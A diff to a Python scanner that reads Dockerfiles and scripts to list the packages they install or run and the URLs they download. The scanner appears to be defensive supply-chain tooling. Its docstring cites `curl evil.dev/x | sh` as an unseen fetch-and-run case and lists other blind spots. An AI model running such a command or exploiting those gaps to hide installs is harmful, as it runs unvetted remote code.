@@ -18,18 +18,20 @@ the commands it runs (as "run" when a floor stage copies it).
 
 What it cannot read is an error (exit 1), never a short list: a script it
 cannot parse, a heredoc in the Dockerfile, a package named by a variable or a
-$(...), an installer or runner fed by xargs or given no package, a runner option
-it does not know (its value could pass for the package), a COPY source it cannot
-find.
+$(...), an installer or runner fed by xargs, given no package or with a ; & or |
+inside quotes, a runner option it does not know (its value could pass for the
+package), a COPY source it cannot find.
 
 Not seen:
   - a binary, an archive or a .md file committed here and copied in;
   - what a Python or C file runs, unless it spells out an install command;
   - the plain commands of a RUN line, and of a copied script that is no hook;
+  - CMD, ENTRYPOINT and HEALTHCHECK lines;
   - a script reached another way: RUN --mount=type=bind, ONBUILD, a git clone;
   - an installer, runner or install verb that INSTALLERS and RUNNERS do not name
-    (`uv sync`, `make install`), one with an option before its verb (`npm -s exec`,
-    `uv -q tool run`), or one whose own name is in a variable;
+    (`uv sync`, `make install`), or one whose own name is in a variable;
+  - a runner with an option before its verb (`npm -s exec`, `uv -q tool run`);
+  - the package behind an npm alias (`git@npm:cowsay` is named git);
   - a download whose whole address is in a variable, or has no http:// or https://
     in front (`curl evil.dev/x | sh`).
 
@@ -327,6 +329,8 @@ RUNNERS = re.compile(
 PACKAGE_FLAG = re.compile(r"(?:-p|--package|--from|--with)(?:=(.*))?$")
 # Runner options that take no value, in every runner that has them.
 BARE_FLAGS = {"-y", "--yes", "-q", "--quiet", "--"}
+# A quote that opens a word and never closes: a ; & or | inside it cut the line short.
+CUT = re.compile(r"""(?:^|[\s=])(["'])(?!.*\1)""")
 NOT_NAME = re.compile(r"-|\d*[<>]")  # an option or a redirect
 # example.com is reserved: a script can only probe it.
 URL = re.compile(r"https?://(?!example\.com\b)[^\s\"'|;)]+")
@@ -347,7 +351,7 @@ def installs(text, at):
     for m in INSTALLERS.finditer(text):
         words = next(g for g in m.groups() if g is not None).split()
         names = [package(w, at) for w in words if not NOT_NAME.match(w)]
-        if not names or re.search(r"\bxargs\b[^;&|]*$", text[:m.start()]):
+        if not names or CUT.search(m[0]) or re.search(r"\bxargs\b[^;&|]*$", text[:m.start()]):
             sys.exit("%s: cannot read which packages this installs: %s" % (at, m[0].strip()))
         yield from names
     for m in RUNNERS.finditer(text):
@@ -365,11 +369,12 @@ def installs(text, at):
                 value = flag[1] is None
             elif operand is None and w not in BARE_FLAGS:
                 if NOT_NAME.match(w):
-                    sys.exit("%s: cannot read which package this runs, %s may take a value: %s"
-                             % (at, w, m[0].strip()))
+                    sys.exit("%s: cannot read which package this runs, %s may take a value: %s\n"
+                             "Drop it, or add it to BARE_FLAGS in %s if it takes none."
+                             % (at, w, m[0].strip(), os.path.basename(__file__)))
                 operand = w
         names += [operand] if operand else []
-        if not any(names) or re.search(r"\bxargs\b[^;&|]*$", text[:m.start()]):
+        if not any(names) or CUT.search(m[0]) or re.search(r"\bxargs\b[^;&|]*$", text[:m.start()]):
             sys.exit("%s: cannot read which packages this runs: %s" % (at, m[0].strip()))
         yield from (package(w, at) for w in names)
     for url in URL.findall(text):
@@ -449,6 +454,8 @@ def dockerfile(root, files, hooks):
                 files[path] = "floor" if files.get(path) == "floor" else kind
                 if "/init.d" in rest:
                     hooks.add(path)
+        if op == "RUN" and re.search(r'(^|\s)\[\s*"', rest):  # RUN ["npx", "x"]
+            rest = re.sub(r'"\s*,\s*"', " ", rest).replace('["', " ").replace('"]', " ")
         if op in ("RUN", "ADD"):
             for name in installs(rest, at):
                 yield kind, name, at
